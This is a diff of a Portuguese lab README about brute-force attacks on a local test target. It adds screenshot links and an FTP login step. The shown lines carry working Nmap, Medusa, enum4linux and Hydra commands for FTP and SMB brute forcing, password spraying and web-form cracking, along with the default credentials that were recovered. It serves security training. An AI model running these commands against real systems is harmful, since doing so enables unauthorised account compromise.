@@ -24,6 +24,8 @@ Foi realizado um scan com Nmap para identificar os serviços rodando no alvo:
 `nmap -sV -p 21,22,80,139,445 192.168.56.102`
 *Resultado: Portas FTP, SSH, HTTP e SMB abertas.*
 
+Imagem Ilustrativa: https://github.com/ISAGOGE-TECNOLOGIA/kali-medusa-bruteforce-lab/blob/main/images/Imagem4.png
+
 ## 🎯 Cenários de Ataque
 
 ### 1. Força Bruta em FTP (Medusa)
@@ -36,6 +38,18 @@ medusa -h 192.168.56.102 -U wordlists/users.txt -P wordlists/passwords.txt -M ft
 
 Resultado: Credencial encontrada (msfadmin:msfadmin).
 
+Imagem Ilustrativa: https://github.com/ISAGOGE-TECNOLOGIA/kali-medusa-bruteforce-lab/blob/main/images/Imagem5.png
+
+Conexão com dados encontrados FTP
+
+**Comando executado:**
+
+ftp 192.168.56.102
+
+Resultado: Login com sucesso
+
+Imagem Ilustrativa: https://github.com/ISAGOGE-TECNOLOGIA/kali-medusa-bruteforce-lab/blob/main/images/Imagem6.png
+
 
 ## 2. Password Spraying em SMB
 
@@ -45,19 +59,27 @@ Enumeração:
 
 enum4linux -U 192.168.56.102 | tee results/smb_users_raw.txt
 
+Imagem Ilustrativa: https://github.com/ISAGOGE-TECNOLOGIA/kali-medusa-bruteforce-lab/blob/main/images/Imagem7.png
+
 Ataque (Spraying):
 
 medusa -h 192.168.56.102 -U wordlists/smb_users.txt -p msfadmin -M smbnt -t 2
 Resultado: Acesso administrativo concedido à conta msfadmin.
 
+Imagem Ilustrativa: https://github.com/ISAGOGE-TECNOLOGIA/kali-medusa-bruteforce-lab/blob/main/images/Imagem14.png
+Imagem Ilustrativa: https://github.com/ISAGOGE-TECNOLOGIA/kali-medusa-bruteforce-lab/blob/main/images/Imagem16.png
 
 ## 3. Força Bruta em Formulário Web (DVWA)
 O DVWA foi configurado no nível de segurança "Low" para permitir automação. Devido a limitações do Medusa com formulários complexos, utilizou-se o Hydra.
+
+Imagem Ilustrativa: https://github.com/ISAGOGE-TECNOLOGIA/kali-medusa-bruteforce-lab/blob/main/images/Imagem19.png
 
 Comando executado:
 
 hydra -l admin -P wordlists/passwords.txt 192.168.56.102 http-post-form "/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:Login failed" -V
 Resultado: Credencial encontrada (admin:password).
+
+Imagem Ilustrativa: https://github.com/ISAGOGE-TECNOLOGIA/kali-medusa-bruteforce-lab/blob/main/images/Imagem20.png
 
 
 ## 🛡️ Recomendações de Mitigação
